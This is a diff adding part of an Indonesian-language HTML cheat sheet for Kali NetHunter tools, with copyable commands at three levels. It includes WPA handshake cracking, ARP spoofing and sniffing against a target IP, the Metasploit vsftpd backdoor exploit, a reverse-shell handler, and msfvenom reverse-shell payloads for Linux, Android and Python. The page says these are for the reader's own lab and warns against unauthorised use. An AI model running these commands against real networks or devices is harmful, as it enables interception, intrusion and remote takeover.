+                <p class="tool-desc">Otomatisasi audit WiFi: scan, pilih target, capture handshake, dan crack — semua dalam satu perintah.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>sudo wifite</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># hanya target WPA + pakai wordlist rockyou
+sudo wifite --wpa --dict /usr/share/wordlists/rockyou.txt</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># target BSSID tertentu + waktu terbatas + kill proses konflik
+sudo wifite --bssid AA:BB:CC:DD:EE:FF \
+  --dict /usr/share/wordlists/rockyou.txt \
+  --kill --no-pmkid -c 6</code></pre></div>
+              </article>
+            </div>
+          </div>
+
+          <!-- MITM -->
+          <div class="cat-block" id="mitm">
+            <div class="cat-head"><span class="cat-ico c-red"><svg class="icon st-ic"><use href="#i-shuffle"/></svg></span><div><h3>Sniffing &amp; MITM</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Menyadap lalu lintas jaringan sendiri untuk memahami cara kerja protokol dan menemukan data yang tidak terenkripsi.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-wireshark">
+                <div class="tool-head"><span class="ic-box c-blue"><svg class="icon st-ic"><use href="#i-wave"/></svg></span><div><h3>tcpdump / Tshark</h3><span class="tool-kat">Packet Capture</span><div class="badges"><span class="badge c-blue">Sniffing</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Menangkap paket jaringan dalam mode CLI. <b>tcpdump</b> untuk ringkas, <b>tshark</b> untuk analisis lebih dalam seperti Wireshark.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># tangkap 20 paket di interface wlan0
+sudo tcpdump -i wlan0 -c 20
+
+# tangkap lalu simpan ke file .pcap
+sudo tcpdump -i wlan0 -w hasil.pcap</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># filter hanya HTTP port 80
+sudo tcpdump -i wlan0 -A 'tcp port 80'
+
+# baca kembali file pcap
+tcpdump -r hasil.pcap -nn</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># filter kompleks: host tertentu + port + verbose
+sudo tcpdump -i wlan0 -nn -vv -s 0 \
+  'host 192.168.1.10 and (tcp port 80 or tcp port 443)' \
+  -w detail.pcap
+
+# ekstrak field spesifik pakai tshark
+tshark -r detail.pcap -T fields -e ip.src -e ip.dst -e http.host</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-ettercap">
+                <div class="tool-head"><span class="ic-box c-red"><svg class="icon st-ic"><use href="#i-shuffle"/></svg></span><div><h3>Ettercap</h3><span class="tool-kat">MITM Suite</span><div class="badges"><span class="badge c-red">MITM</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Melakukan ARP spoofing dan sniffing di jaringan lokal untuk menguji ketahanan jaringan lab terhadap MITM.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># scan host di jaringan lokal
+sudo ettercap -T -q -i wlan0 -M arp // //</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># ARP spoof antara gateway dan satu target
+sudo ettercap -T -q -i wlan0 \
+  -M arp:remote /192.168.1.1// /192.168.1.10//</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># mode teks + filter + log ke file
+sudo ettercap -T -q -i wlan0 \
+  -M arp:remote /192.168.1.1// /192.168.1.10// \
+  -F filter.ef -L lab_mitm.log</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-alert"/></svg><span>ARP spoofing hanya untuk jaringan lab milik sendiri.</span></p>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-bettercap">
+                <div class="tool-head"><span class="ic-box c-purple"><svg class="icon st-ic"><use href="#i-eye"/></svg></span><div><h3>Bettercap</h3><span class="tool-kat">Modern MITM</span><div class="badges"><span class="badge c-purple">MITM</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Pengganti modern Ettercap: ARP spoof, sniffing, dan DNS spoofing lewat antarmuka interaktif yang bersih.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># jalankan interaktif di interface wlan0
+sudo bettercap -iface wlan0</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># di dalam prompt bettercap:
+#   net.probe on
+#   net.show
+#   set arp.spoof.targets 192.168.1.10
+#   arp.spoof on
+#   net.sniff on</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># skrip one-shot: ARP spoof + sniff + output ke file
+sudo bettercap -iface wlan0 -eval \
+  "set arp.spoof.targets 192.168.1.10; \
+   set net.sniff.output lab.pcap; \
+   arp.spoof on; net.sniff on"</code></pre></div>
+              </article>
+            </div>
+          </div>
+
+          <!-- EXPLOIT -->
+          <div class="cat-block" id="exploit">
+            <div class="cat-head"><span class="cat-ico c-red"><svg class="icon st-ic"><use href="#i-skull"/></svg></span><div><h3>Eksploitasi</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Menguji kerentanan sistem lab sendiri dengan exploit yang sudah diketahui. Selalu gunakan target yang sah dan berizin.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-metasploit">
+                <div class="tool-head"><span class="ic-box c-red"><svg class="icon st-ic"><use href="#i-skull"/></svg></span><div><h3>Metasploit</h3><span class="tool-kat">Exploit Framework</span><div class="badges"><span class="badge c-red">Exploit</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Framework eksploitasi paling lengkap: modul exploit, payload, encoder, dan sesi interaktif.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># buka msfconsole
+msfconsole
+
+# di dalamnya:
+#   search vsftpd
+#   use exploit/unix/ftp/vsftpd_234_backdoor</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># konfigurasi + jalankan exploit
+set RHOSTS 192.168.1.10
+set RPORT 21
+run</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># payload + encoder + opsi advance
+use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST 192.168.1.5
+set LPORT 4444
+set ExitOnSession false
+run -j</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-alert"/></svg><span>Gunakan hanya pada lab milik sendiri (mis. Metasploitable).</span></p>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-searchsploit">
+                <div class="tool-head"><span class="ic-box c-gold"><svg class="icon st-ic"><use href="#i-search"/></svg></span><div><h3>Searchsploit</h3><span class="tool-kat">Exploit-DB Search</span><div class="badges"><span class="badge c-gold">Recon</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Mencari exploit yang sudah dipublikasikan di Exploit-DB berdasarkan nama software, versi, atau hasil scan Nmap.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>searchsploit apache 2.4</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># cari berdasarkan versi persis
+searchsploit "Apache 2.4.49"
+
+# tampilkan path exploit
+searchsploit -p 50383</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># cari dari hasil scan Nmap XML (dari -oA)
+searchsploit --nmap scan_lab.xml
+
+# salin exploit ke folder kerja
+searchsploit -m 50383</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-msfvenom">
+                <div class="tool-head"><span class="ic-box c-purple"><svg class="icon st-ic"><use href="#i-bolt"/></svg></span><div><h3>msfvenom</h3><span class="tool-kat">Payload Generator</span><div class="badges"><span class="badge c-purple">Payload</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Membuat payload (reverse shell, meterpreter, dll) dalam berbagai format untuk pengujian lab.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># payload Linux ELF sederhana
+msfvenom -p linux/x64/shell_reverse_tcp \
+  LHOST=192.168.1.5 LPORT=4444 -f elf -o shell.elf</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># payload Android APK untuk lab
+msfvenom -p android/meterpreter/reverse_tcp \
+  LHOST=192.168.1.5 LPORT=4444 -o lab.apk
+
+# payload Python
+msfvenom -p python/meterpreter/reverse_tcp \
+  LHOST=192.168.1.5 LPORT=4444 -o lab.py</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># encoder + iterasi + format C
+msfvenom -p linux/x64/meterpreter/reverse_tcp \
+  LHOST=192.168.1.5 LPORT=4444 \
+  -e x64/xor_dynamic -i 5 \
+  -f c -o payload.c
+
+# cek daftar payload/encoder
+msfvenom -l payloads | grep linux</code></pre></div>
+                <p class="tool-note"><svg class="icon st-ic"><use href="#i-alert"/></svg><span>Payload hanya untuk target lab milik sendiri.</span></p>
+              </article>
+            </div>
+          </div>
+
+          <!-- FORENSIK -->
+          <div class="cat-block" id="forensik">
+            <div class="cat-head"><span class="cat-ico c-blue"><svg class="icon st-ic"><use href="#i-search"/></svg></span><div><h3>Forensik &amp; Stego</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Menganalisis file, metadata, dan data tersembunyi — berguna untuk CTF, investigasi, dan memahami format file.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-binwalk">
+                <div class="tool-head"><span class="ic-box c-blue"><svg class="icon st-ic"><use href="#i-box"/></svg></span><div><h3>Binwalk</h3><span class="tool-kat">Firmware Analyzer</span><div class="badges"><span class="badge c-blue">Forensik</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Menganalisis isi file biner (firmware, image, arsip) dan mengekstrak file yang tertanam di dalamnya.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>binwalk firmware.bin</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># ekstrak file tertanam
+binwalk -e firmware.bin
+
+# scan rekursif
+binwalk -Me firmware.bin</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># signature + entropi + entropy plot
+binwalk -E -B firmware.bin
+
+# ekstrak dengan direktori output khusus
+binwalk -e --directory=hasil_ekstrak firmware.bin</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-exiftool">
+                <div class="tool-head"><span class="ic-box c-gold"><svg class="icon st-ic"><use href="#i-image"/></svg></span><div><h3>ExifTool</h3><span class="tool-kat">Metadata Reader</span><div class="badges"><span class="badge c-gold">Forensik</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Membaca dan menghapus metadata file (foto, dokumen, video): GPS, kamera, tanggal, software.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code>exiftool foto.jpg</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># metadata lengkap satu file
+exiftool -a -u -g1 foto.jpg
+
+# baca GPS saja
+exiftool -GPS:all foto.jpg</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># hapus semua metadata (sanitasi sebelum berbagi file)
+exiftool -all= -overwrite_original foto.jpg
+
+# scan metadata semua file di folder + output JSON
+exiftool -r -json . > metadata.json</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-steghide">
+                <div class="tool-head"><span class="ic-box c-green"><svg class="icon st-ic"><use href="#i-lock"/></svg></span><div><h3>Steghide</h3><span class="tool-kat">Steganography</span><div class="badges"><span class="badge c-green">Stego</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Menyembunyikan dan mengekstrak data di dalam file gambar/audio dengan enkripsi password.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># sembunyikan file teks ke gambar
+steghide embed -cf foto.jpg -ef pesan.txt -p rahasia
+
+# ekstrak kembali
+steghide extract -sf foto.jpg -p rahasia</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># lihat info file yang ditanam
+steghide info foto.jpg
+
+# extract tanpa prompt
+steghide extract -sf foto.jpg -p rahasia -xf hasil.txt</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># embed dengan kompresi & passphrase dari file
+steghide embed -cf foto.jpg -ef rahasia.zip \
+  -p "$(cat pass.txt)" -z 9 -e rijndael-256
+
+# coba ekstrak tanpa password (deteksi file)
+steghide extract -sf foto.jpg -p "" -f</code></pre></div>
+              </article>
+            </div>
+          </div>
+
+          <!-- UTILITAS -->
+          <div class="cat-block" id="utilitas">
+            <div class="cat-head"><span class="cat-ico c-cyan"><svg class="icon st-ic"><use href="#i-chip"/></svg></span><div><h3>Utilitas Sistem</h3><span class="cat-count">3 tools</span></div></div>
+            <p class="cat-sub">Alat pendukung untuk tunneling, proxy, dan manajemen sesi di lingkungan lab.</p>
+            <div class="grid-tools">
+              <article class="tool-card spotlight reveal" id="tool-tor">
+                <div class="tool-head"><span class="ic-box c-purple"><svg class="icon st-ic"><use href="#i-onion"/></svg></span><div><h3>Tor</h3><span class="tool-kat">Anonymity Network</span><div class="badges"><span class="badge c-purple">Proxy</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Menjalankan layanan Tor untuk routing trafik melalui jaringan onion.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># jalankan layanan Tor
+sudo service tor start
+
+# cek IP keluar via proxy SOCKS5
+curl --socks5 127.0.0.1:9050 https://check.torproject.org/api/ip</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># jalankan di background + pantau log
+sudo tor &amp;
+tail -f /var/log/tor/log</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># torrc kustom: control port + exit node tertentu
+cat &lt;&lt;EOF &gt; /tmp/torrc
+SocksPort 9050
+ControlPort 9051
+ExitNodes {nl}
+StrictNodes 1
+EOF
+tor -f /tmp/torrc</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-proxychains">
+                <div class="tool-head"><span class="ic-box c-cyan"><svg class="icon st-ic"><use href="#i-shuffle"/></svg></span><div><h3>Proxychains</h3><span class="tool-kat">Proxy Chain</span><div class="badges"><span class="badge c-cyan">Proxy</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Memaksa trafik aplikasi melewati rantai proxy (Tor, SOCKS5, HTTP) untuk pengujian lab.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># jalankan perintah lewat proxy default (Tor)
+proxychains4 curl https://check.torproject.org/api/ip</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># edit konfigurasi chain
+sudo nano /etc/proxychains4.conf
+
+# contoh baris SOCKS5 di bagian [ProxyList]:
+# socks5 127.0.0.1 9050</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># mode dynamic chain + DNS melalui proxy
+proxychains4 -f /etc/proxychains4.conf -q \
+  nmap -sT -Pn 192.168.1.10</code></pre></div>
+              </article>
+
+              <article class="tool-card spotlight reveal" id="tool-sshuttle">
+                <div class="tool-head"><span class="ic-box c-green"><svg class="icon st-ic"><use href="#i-lock"/></svg></span><div><h3>SSH Tunneling</h3><span class="tool-kat">Port Forwarding</span><div class="badges"><span class="badge c-green">Tunnel</span><span class="badge c-gray">Preinstalled</span></div></div></div>
+                <p class="tool-desc">Membuat tunnel SSH untuk port forwarding lokal, remote, dan dinamis (SOCKS) pada lab sendiri.</p>
+                <div class="code-group lv1"><div class="cg-head"><span class="cg-label"><span class="dot g"></span>Dasar</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># local port forwarding: akses port 8080 server via 127.0.0.1:9000
+ssh -L 9000:127.0.0.1:8080 user@192.168.1.10</code></pre></div>
+                <div class="code-group lv2"><div class="cg-head"><span class="cg-label"><span class="dot y"></span>Menengah</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># dynamic SOCKS proxy di port 1080
+ssh -D 1080 -N -f user@192.168.1.10
+
+# remote port forwarding
+ssh -R 9000:127.0.0.1:80 user@192.168.1.10</code></pre></div>
+                <div class="code-group lv3"><div class="cg-head"><span class="cg-label"><span class="dot r"></span>Terumit</span><button class="copy" type="button"><svg class="icon st-ic"><use href="#i-copy"/></svg>Salin</button></div><pre><code># tunnel dengan key + keepalive + compression
+ssh -i ~/.ssh/lab_key -o ServerAliveInterval=30 \
+  -o Compression=yes -D 1080 -N -f user@192.168.1.10
+
+# cek tunnel aktif
+ss -tlnp | grep 1080</code></pre></div>
+              </article>
+            </div>
+          </div>
+        </div>
+
+        <!-- ================= PANEL: FAQ ================= -->
+        <div class="tab-panel" id="panel-faq" role="tabpanel" aria-labelledby="tab-faq">
+          <div class="sec-head">
+            <span class="kicker"><svg class="icon st-ic"><use href="#i-info"/></svg> FAQ</span>
+            <h2 class="sec-title">Pertanyaan <span class="grad-text">Yang Sering Ditanya</span></h2>
+            <p class="sec-sub">Jawaban singkat untuk masalah yang paling sering muncul saat instalasi dan pemakaian.</p>
+          </div>
+          <div class="faq">
+            <details open><summary>Termux dari Play Store error saat instalasi?</summary><div class="faq-body">Ya. Versi Play Store memakai signature berbeda. Hapus dulu, lalu pasang dari <code>store.nethunter.com</code> atau <code>f-droid.org</code>.</div></details>
+            <details><summary>Kenapa Termux terlihat beku saat pertama dibuka?</summary><div class="faq-body">Normal — cukup ketuk layar atau tekan Enter sekali, proses bootstrap sedang berjalan.</div></details>
+            <details><summary>Instalasi berhenti di tengah saat mengekstrak rootfs?</summary><div class="faq-body">Koneksi terputus atau layar mati. Aktifkan <i>stay awake</i>, gunakan WiFi stabil, lalu ulangi <code>./install-nethunter-termux</code>.</div></details>
+            <details><summary>KeX tersambung tapi layar hitam?</summary><div class="faq-body">Coba <code>nethunter -r kex kill</code> lalu mulai ulang. Untuk Termux-X11, tambahkan <code>-legacy-drawing</code> atau <code>--shared-tmp</code>.</div></details>
+            <details><summary>Termux-X11 tidak menemukan display :0 dari dalam Kali?</summary><div class="faq-body">Jalankan X server dengan <code>termux-x11 :0 --shared-tmp</code>, lalu di dalam Kali set <code>export DISPLAY=:0</code>.</div></details>
+            <details><summary>Apakah semua tool di sini berjalan tanpa root?</summary><div class="faq-body">Sebagian besar ya. Wireless monitor mode dan beberapa fitur raw socket butuh adapter USB OTG + hak root di perangkat.</div></details>
+            <details><summary>Bolehkah memakai tool ini ke jaringan orang lain?</summary><div class="faq-body">Tidak. Gunakan hanya pada perangkat/jaringan milik sendiri atau dengan izin tertulis. Tanpa izin, itu melanggar hukum.</div></details>
+          </div>
+        </div>
+
+      </div><!-- /tab-panels -->
+    </div><!-- /tabs -->
+  </div>
+</section>
+</main>
+
+<button id="toTop" aria-label="Kembali ke atas"><svg class="icon st-ic"><use href="#i-up"/></svg></button>
+
+<footer class="site-foot">
+  <div class="container foot-in">
+    <div class="foot-brand">
+      <svg viewBox="0 0 100 100"><use href="#logo-kali"/></svg>
+      <div><b>NetHunter ID</b><div style="color:var(--dim);font-size:12px">Panduan terminal bahasa Indonesia</div></div>
+    </div>
+    <div class="foot-links">
+      <a href="#panel-panduan">Panduan</a>
+      <a href="#panel-dasar">Dasar Terminal</a>
+      <a href="#panel-tools">Tools</a>
+      <a href="#panel-faq">FAQ</a>
+    </div>
+  </div>
+  <div class="container foot-note">Materi edukasi untuk belajar pada perangkat dan jaringan milik sendiri atau dengan izin tertulis. Penulis tidak bertanggung jawab atas penyalahgunaan.</div>
+</footer>
+
+<script>
+/* ============================================================
+   1. TERMINAL ANIMASI
+   ============================================================ */
+(function(){
+  const lines = [
+    {t:'p-g', v:'┌──(kali㉿nethunter)-[~]'},
+    {t:'p-g', v:'└─$ ', end:'nh'},
+    {t:'out', v:'[*] Memeriksa rootfs NetHunter... OK'},
+    {t:'out-ok', v:'[+] Termux-X11 siap di display :0'},
+    {t:'p-g', v:'┌──(kali㉿nethunter)-[~]'},
+    {t:'p-g', v:'└─$ ', end:'nethunter kex &'},
+    {t:'out-warn', v:'[*] Menyalakan desktop XFCE4...'},
+    {t:'out-ok', v:'[+] KeX aktif di 127.0.0.1:5901'},
+    {t:'p-g', v:'┌──(kali㉿nethunter)-[~]'},
+    {t:'p-g', v:'└─$ ', end:'nmap -sV -sC 192.168.1.10'},
+    {t:'out', v:'Starting Nmap 7.94 ( https://nmap.org )'},
+    {t:'out-hi', v:'PORT     STATE SERVICE  VERSION'},
+    {t:'out-ok', v:'22/tcp   open  ssh      OpenSSH 8.9'},
+    {t:'out-ok', v:'80/tcp   open  http     Apache httpd 2.4.49'},
+    {t:'out-ok', v:'443/tcp  open  ssl/http Apache httpd 2.4.49'},
+    {t:'out', v:'Nmap done: 1 IP address (1 host up) scanned'},
+    {t:'p-g', v:'┌──(kali㉿nethunter)-[~]'},
+    {t:'p-g', v:'└─$ ', end:'searchsploit apache 2.4.49'}
+  ];
+  const box = document.getElementById('termLines');
+  if(!box) return;
+  const reduce = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  let i = 0;
+
+  function typeLine(line){
+    return new Promise(resolve=>{
+      const div = document.createElement('div');
+      div.className = 't-line';
+      const pre = document.createElement('span');
+      pre.className = line.t;
+      div.appendChild(pre);
+      const cur = document.createElement('span');
+      cur.className = 'cursor';
+      div.appendChild(cur);
+      box.appendChild(div);
+      box.scrollTop = box.scrollHeight;
+
+      if(line.end !== undefined){
+        let j = 0;
+        const full = line.end;
+        if(reduce){ pre.textContent = full; cur.remove(); resolve(); return; }
+        (function step(){
+          pre.textContent = full.slice(0, ++j);
+          box.scrollTop = box.scrollHeight;
+          if(j < full.length){ setTimeout(step, 38 + Math.random()*40); }
+          else { cur.remove(); resolve(); }
+        })();
+      } else {
+        pre.textContent = line.v;
+        cur.remove();
+        setTimeout(resolve, reduce ? 0 : 90);
+      }
+    });
+  }
+
+  async function run(){
+    while(i < lines.length){
+      await typeLine(lines[i++]);
+      if(box.children.length > 40) box.removeChild(box.firstChild);
+    }
+    const last = document.createElement('div');
+    last.className = 't-line';
+    last.innerHTML = '<span class="p-g">└─$ </span><span class="cursor"></span>';
+    box.appendChild(last);
+  }
+  run();
+})();
+
+/* ============================================================
+   2. HEADER SCROLL + PROGRESS + BACK TO TOP
+   ============================================================ */
+(function(){
+  const hdr = document.getElementById('siteHeader');
+  const bar = document.getElementById('progress');
+  const top = document.getElementById('toTop');
+  function onScroll(){
+    const y = window.scrollY || document.documentElement.scrollTop;
+    hdr.classList.toggle('scrolled', y > 10);
+    const h = document.documentElement.scrollHeight - window.innerHeight;
+    bar.style.width = h > 0 ? (y / h * 100) + '%' : '0%';
+    top.classList.toggle('show', y > 600);
+  }
+  window.addEventListener('scroll', onScroll, {passive:true});
+  onScroll();
+  top.addEventListener('click', ()=> window.scrollTo({top:0, behavior:'smooth'}));
+})();
+
+/* ============================================================
+   3. BURGER MENU
+   ============================================================ */
+(function(){
+  const b = document.getElementById('burger');
+  const nav = document.getElementById('mobileNav');
+  b.addEventListener('click', ()=>{
+    const open = nav.classList.toggle('open');
+    b.classList.toggle('open', open);
+    b.setAttribute('aria-expanded', open);
+    document.body.classList.toggle('nav-lock', open);
+  });
+  nav.querySelectorAll('a').forEach(a=>a.addEventListener('click', ()=>{
+    nav.classList.remove('open');
+    b.classList.remove('open');
+    b.setAttribute('aria-expanded','false');
+    document.body.classList.remove('nav-lock');
+  }));
+})();
+
+/* ============================================================
+   4. COPY CODE PRO — clipboard API + fallback + status
+   ============================================================ */
+(function(){
+  async function copyText(text){
+    try{
+      if(navigator.clipboard && window.isSecureContext){
+        await navigator.clipboard.writeText(text);
+        return true;
+      }
+    }catch(e){}
+    // fallback textarea
+    try{
+      const ta = document.createElement('textarea');
+      ta.value = text;
+      ta.style.position = 'fixed';
+      ta.style.opacity = '0';
+      document.body.appendChild(ta);
+      ta.select();
+      const ok = document.execCommand('copy');
+      ta.remove();
+      return ok;
+    }catch(e){ return false; }
+  }
+
+  document.querySelectorAll('.copy').forEach(btn=>{
+    btn.addEventListener('click', async e=>{
+      e.preventDefault();
+      e.stopPropagation();
+      const group = btn.closest('.code-group');
+      const code = group ? group.querySelector('code') : null;
+      if(!code) return;
+      const text = code.innerText.replace(/\u00a0/g,' ');
+      const ok = await copyText(text);
+
+      const original = btn.innerHTML;
+      btn.classList.remove('ok','fail');
+      btn.classList.add(ok ? 'ok' : 'fail');
+      btn.innerHTML = ok
+        ? '<svg class="icon st-ic"><use href="#i-check"/></svg>Tersalin'
+        : '<svg class="icon st-ic"><use href="#i-alert"/></svg>Gagal';
+
+      clearTimeout(btn._t);
+      btn._t = setTimeout(()=>{
+        btn.classList.remove('ok','fail');
+        btn.innerHTML = original;
+      }, 1800);
+    });
+  });
